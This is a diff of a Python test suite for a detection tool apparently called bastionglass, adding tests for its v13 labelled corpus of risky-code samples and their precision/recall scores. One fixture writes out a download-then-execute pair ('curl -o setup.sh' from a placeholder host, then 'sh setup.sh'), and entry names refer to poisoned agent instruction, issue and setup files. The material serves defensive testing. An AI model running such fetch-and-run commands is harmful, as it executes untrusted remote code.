@@ -2864,7 +2864,7 @@ class Corpus(unittest.TestCase):
         cases = {
             "v9 schema with v8 version": json.dumps({"schema": "bastionglass.corpus.v9", "version": "8", "entries": [good_entry]}).encode(),
             "v9 schema with v10 version": json.dumps({"schema": "bastionglass.corpus.v9", "version": "10", "entries": [good_entry]}).encode(),
-            "v13 schema": json.dumps({"schema": "bastionglass.corpus.v13", "version": "13", "entries": [good_entry]}).encode(),
+            "v14 schema": json.dumps({"schema": "bastionglass.corpus.v14", "version": "14", "entries": [good_entry]}).encode(),
         }
         for label, raw in cases.items():
             with self.subTest(label=label):
@@ -2983,7 +2983,7 @@ class Corpus(unittest.TestCase):
         cases = {
             "v10 schema with v9 version": json.dumps({"schema": "bastionglass.corpus.v10", "version": "9", "entries": [good_entry]}).encode(),
             "v10 schema with v11 version": json.dumps({"schema": "bastionglass.corpus.v10", "version": "11", "entries": [good_entry]}).encode(),
-            "v13 schema": json.dumps({"schema": "bastionglass.corpus.v13", "version": "13", "entries": [good_entry]}).encode(),
+            "v14 schema": json.dumps({"schema": "bastionglass.corpus.v14", "version": "14", "entries": [good_entry]}).encode(),
         }
         for label, raw in cases.items():
             with self.subTest(label=label):
@@ -3107,7 +3107,7 @@ class Corpus(unittest.TestCase):
         cases = {
             "v11 schema with v10 version": json.dumps({"schema": "bastionglass.corpus.v11", "version": "10", "entries": [good_entry]}).encode(),
             "v11 schema with v12 version": json.dumps({"schema": "bastionglass.corpus.v11", "version": "12", "entries": [good_entry]}).encode(),
-            "v13 schema": json.dumps({"schema": "bastionglass.corpus.v13", "version": "13", "entries": [good_entry]}).encode(),
+            "v14 schema": json.dumps({"schema": "bastionglass.corpus.v14", "version": "14", "entries": [good_entry]}).encode(),
         }
         for label, raw in cases.items():
             with self.subTest(label=label):
@@ -3239,7 +3239,7 @@ class Corpus(unittest.TestCase):
         cases = {
             "v12 schema with v11 version": json.dumps({"schema": "bastionglass.corpus.v12", "version": "11", "entries": [good_entry]}).encode(),
             "v12 schema with v13 version": json.dumps({"schema": "bastionglass.corpus.v12", "version": "13", "entries": [good_entry]}).encode(),
-            "v13 schema": json.dumps({"schema": "bastionglass.corpus.v13", "version": "13", "entries": [good_entry]}).encode(),
+            "v14 schema": json.dumps({"schema": "bastionglass.corpus.v14", "version": "14", "entries": [good_entry]}).encode(),
         }
         for label, raw in cases.items():
             with self.subTest(label=label):
@@ -3258,6 +3258,126 @@ class Corpus(unittest.TestCase):
         self.assertIn("fourteen rules", readme)
         self.assertIn("correlation", readme)
         self.assertNotIn("117 entries", readme)
+
+    def shipped_corpus_v13(self):
+        return str(Path(bg.__file__).parent / "corpus" / "v13")
+
+    def test_shipped_corpus_v13_evaluates_clean(self):
+        result = bg.evaluate_corpus(self.shipped_corpus_v13())
+        self.assertEqual(result["schema"], "bastionglass.corpus-evaluation.v1")
+        self.assertEqual(result["corpus_version"], "13")
+        self.assertEqual(result["entries_evaluated"], 142)
+        # v13's labels are current: the ten new entries measure the G41
+        # archive-extract-and-execute rule, and no frozen fixture carries
+        # a tar/unzip command, so there are no mismatches — the frozen
+        # v12 manifest is untouched.
+        self.assertEqual(result["mismatches"], [])
+        self.assertEqual(result["overall"]["true_positives"], 74)
+        self.assertEqual(result["overall"]["false_positives"], 0)
+        self.assertEqual(result["overall"]["false_negatives"], 0)
+        self.assertEqual(result["overall"]["precision"], 1.0)
+        self.assertEqual(result["overall"]["recall"], 1.0)
+        # All fifteen rules now have defined per-rule rates here: the
+        # G41 rule is defined in v13 (TP 5) instead of null as in v12.
+        for rule_id, metrics in result["per_rule"].items():
+            with self.subTest(rule=rule_id):
+                self.assertEqual(metrics["precision"], 1.0)
+                self.assertEqual(metrics["recall"], 1.0)
+        archive = result["per_rule"]["code.archive_extract_and_execute_candidate"]
+        self.assertEqual(archive["true_positives"], 5)
+        # The correlation is unchanged from v12: seven positives
+        # correlate, eight negatives do not, precision/recall 1.0.
+        correlation = result["correlation"]
+        self.assertEqual(correlation["true_positives"], 7)
+        self.assertEqual(correlation["false_positives"], 0)
+        self.assertEqual(correlation["false_negatives"], 0)
+        self.assertEqual(correlation["true_negatives"], 8)
+        self.assertEqual(correlation["precision"], 1.0)
+        self.assertEqual(correlation["recall"], 1.0)
+        self.assertEqual([gap["id"] for gap in result["known_gaps"]],
+                         ["x01-poisoned-agents-md", "x02-poisoned-issue", "x03-poisoned-setup"])
+        self.assertIn("not production efficacy", result["corpus_limits"])
+        self.assertEqual(result["security_verdict"], "not_provided")
+        self.assertNotIn("X" * 32, json.dumps(result))
+        # v13 is a strict superset of frozen v12: the first 132 entries
+        # and every v12 fixture file are byte-identical to v12.
+        v12_manifest = json.loads((Path(bg.__file__).parent / "corpus" / "v12" / "manifest.json").read_text(encoding="utf-8"))
+        v13_manifest = json.loads((Path(bg.__file__).parent / "corpus" / "v13" / "manifest.json").read_text(encoding="utf-8"))
+        self.assertEqual(v13_manifest["entries"][:132], v12_manifest["entries"])
+        for fixture in (Path(bg.__file__).parent / "corpus" / "v12" / "fixtures").iterdir():
+            self.assertEqual(
+                (Path(bg.__file__).parent / "corpus" / "v13" / "fixtures" / fixture.name).read_bytes(),
+                fixture.read_bytes(), fixture.name)
+        # The ten new labels: p62-p66 fire the archive rule, n65-n69
+        # fire nothing.
+        manifest = v13_manifest
+        for entry_id in ("p62-archive-tar-shell-execution",
+                         "p63-archive-unzip-direct-execution",
+                         "p64-archive-tar-explicit-directory",
+                         "p65-archive-chmod-then-execute",
+                         "p66-archive-same-line-execution"):
+            entry = [e for e in manifest["entries"] if e["id"] == entry_id][0]
+            self.assertEqual(entry["expected_rules"], ["code.archive_extract_and_execute_candidate"])
+            self.assertEqual(entry["expected_outcome"], "rules")
+        for entry_id in ("n65-archive-list-only",
+                         "n66-archive-extract-only",
+                         "n67-archive-execute-outside-tree",
+                         "n68-archive-sh-c-execution",
+                         "n69-archive-unzip-list"):
+            entry = [e for e in manifest["entries"] if e["id"] == entry_id][0]
+            self.assertEqual(entry["expected_rules"], [])
+            self.assertEqual(entry["expected_outcome"], "rules")
+        n68 = [e for e in manifest["entries"] if e["id"] == "n68-archive-sh-c-execution"][0]
+        self.assertIn("sh -c", n68["note"])
+        n64 = [e for e in manifest["entries"] if e["id"] == "n64-split-ftp-remote-name"][0]
+        self.assertIn("http(s)-only", n64["note"])
+
+    def test_corpus_v13_schema_accepted(self):
+        path = self.write_corpus(
+            [self.entry("ok", "safe.py", "negative", [], "rules")],
+            {"safe.py": "print('synthetic')\n"},
+            schema="bastionglass.corpus.v13", version="13")
+        result = bg.evaluate_corpus(path)
+        self.assertEqual(result["corpus_version"], "13")
+        self.assertEqual(result["mismatches"], [])
+        self.assertNotIn("correlation", result)
+        # A multi-file entry is accepted in a v13 manifest, as in v12.
+        path = self.write_corpus(
+            [self.multifile_entry("pair", ["a.sh", "b.sh"], "positive", "correlation")],
+            {"a.sh": "curl -o setup.sh https://example.invalid/setup.sh\n",
+             "b.sh": "sh setup.sh\n"},
+            schema="bastionglass.corpus.v13", version="13")
+        result = bg.evaluate_corpus(path)
+        self.assertEqual(result["corpus_version"], "13")
+        self.assertEqual(result["mismatches"], [])
+        self.assertEqual(result["correlation"]["true_positives"], 1)
+        self.assertEqual(result["correlation"]["precision"], 1.0)
+        self.assertEqual(result["correlation"]["recall"], 1.0)
+
+    def test_corpus_v13_schema_version_mismatch_rejected(self):
+        good_entry = self.entry("ok", "safe.py", "negative", [], "rules")
+        cases = {
+            "v13 schema with v12 version": json.dumps({"schema": "bastionglass.corpus.v13", "version": "12", "entries": [good_entry]}).encode(),
+            "v13 schema with v14 version": json.dumps({"schema": "bastionglass.corpus.v13", "version": "14", "entries": [good_entry]}).encode(),
+            "v14 schema": json.dumps({"schema": "bastionglass.corpus.v14", "version": "14", "entries": [good_entry]}).encode(),
+        }
+        for label, raw in cases.items():
+            with self.subTest(label=label):
+                path = self.write_corpus([], {"safe.py": "print('synthetic')\n"}, raw_manifest=raw)
+                with self.assertRaisesRegex(bg.BoundaryError, "invalid_corpus"):
+                    bg.evaluate_corpus(path)
+
+    def test_corpus_v13_readme_matches_version(self):
+        # The v13 README is pinned the same way the v12 one was (G39):
+        # heading, entry count, command and rule count must match the
+        # version, so a stale copy cannot repeat the v7 README error.
+        readme = (Path(bg.__file__).parent / "corpus" / "v13" / "README.md").read_text(encoding="utf-8")
+        self.assertTrue(readme.startswith("# Labeled evaluation corpus v13\n"))
+        self.assertIn("142 entries", readme)
+        self.assertIn("--evaluate-corpus corpus/v13", readme)
+        self.assertIn("fifteen rules", readme)
+        self.assertIn("correlation", readme)
+        self.assertNotIn("132 entries", readme)
         self.assertNotIn("--evaluate-corpus corpus/v11", readme)
 
     def test_corpus_multifile_entry_measured(self):
@@ -3371,7 +3491,7 @@ class Corpus(unittest.TestCase):
         cases = {
             "v8 schema with v7 version": json.dumps({"schema": "bastionglass.corpus.v8", "version": "7", "entries": [good_entry]}).encode(),
             "v8 schema with v9 version": json.dumps({"schema": "bastionglass.corpus.v8", "version": "9", "entries": [good_entry]}).encode(),
-            "v13 schema": json.dumps({"schema": "bastionglass.corpus.v13", "version": "13", "entries": [good_entry]}).encode(),
+            "v14 schema": json.dumps({"schema": "bastionglass.corpus.v14", "version": "14", "entries": [good_entry]}).encode(),
         }
         for label, raw in cases.items():
             with self.subTest(label=label):
@@ -3407,7 +3527,7 @@ class Corpus(unittest.TestCase):
         cases = {
             "v7 schema with v6 version": json.dumps({"schema": "bastionglass.corpus.v7", "version": "6", "entries": [good_entry]}).encode(),
             "v7 schema with v8 version": json.dumps({"schema": "bastionglass.corpus.v7", "version": "8", "entries": [good_entry]}).encode(),
-            "v13 schema": json.dumps({"schema": "bastionglass.corpus.v13", "version": "13", "entries": [good_entry]}).encode(),
+            "v14 schema": json.dumps({"schema": "bastionglass.corpus.v14", "version": "14", "entries": [good_entry]}).encode(),
         }
         for label, raw in cases.items():
             with self.subTest(label=label):
@@ -3429,7 +3549,7 @@ class Corpus(unittest.TestCase):
         cases = {
             "v6 schema with v5 version": json.dumps({"schema": "bastionglass.corpus.v6", "version": "5", "entries": [good_entry]}).encode(),
             "v6 schema with v7 version": json.dumps({"schema": "bastionglass.corpus.v6", "version": "7", "entries": [good_entry]}).encode(),
-            "v13 schema": json.dumps({"schema": "bastionglass.corpus.v13", "version": "13", "entries": [good_entry]}).encode(),
+            "v14 schema": json.dumps({"schema": "bastionglass.corpus.v14", "version": "14", "entries": [good_entry]}).encode(),
         }
         for label, raw in cases.items():
             with self.subTest(label=label):
@@ -3442,7 +3562,7 @@ class Corpus(unittest.TestCase):
         cases = {
             "v5 schema with v4 version": json.dumps({"schema": "bastionglass.corpus.v5", "version": "4", "entries": [good_entry]}).encode(),
             "v5 schema with v6 version": json.dumps({"schema": "bastionglass.corpus.v5", "version": "6", "entries": [good_entry]}).encode(),
-            "v13 schema": json.dumps({"schema": "bastionglass.corpus.v13", "version": "13", "entries": [good_entry]}).encode(),
+            "v14 schema": json.dumps({"schema": "bastionglass.corpus.v14", "version": "14", "entries": [good_entry]}).encode(),
         }
         for label, raw in cases.items():
             with self.subTest(label=label):
@@ -3455,7 +3575,7 @@ class Corpus(unittest.TestCase):
         cases = {
             "v4 schema with v3 version": json.dumps({"schema": "bastionglass.corpus.v4", "version": "3", "entries": [good_entry]}).encode(),
             "v4 schema with v5 version": json.dumps({"schema": "bastionglass.corpus.v4", "version": "5", "entries": [good_entry]}).encode(),
-            "v13 schema": json.dumps({"schema": "bastionglass.corpus.v13", "version": "13", "entries": [good_entry]}).encode(),
+            "v14 schema": json.dumps({"schema": "bastionglass.corpus.v14", "version": "14", "entries": [good_entry]}).encode(),
         }
         for label, raw in cases.items():
             with self.subTest(label=label):
@@ -3477,7 +3597,7 @@ class Corpus(unittest.TestCase):
         cases = {
             "v3 schema with v2 version": json.dumps({"schema": "bastionglass.corpus.v3", "version": "2", "entries": [good_entry]}).encode(),
             "v3 schema with v4 version": json.dumps({"schema": "bastionglass.corpus.v3", "version": "4", "entries": [good_entry]}).encode(),
-            "v13 schema": json.dumps({"schema": "bastionglass.corpus.v13", "version": "13", "entries": [good_entry]}).encode(),
+            "v14 schema": json.dumps({"schema": "bastionglass.corpus.v14", "version": "14", "entries": [good_entry]}).encode(),
         }
         for label, raw in cases.items():
             with self.subTest(label=label):
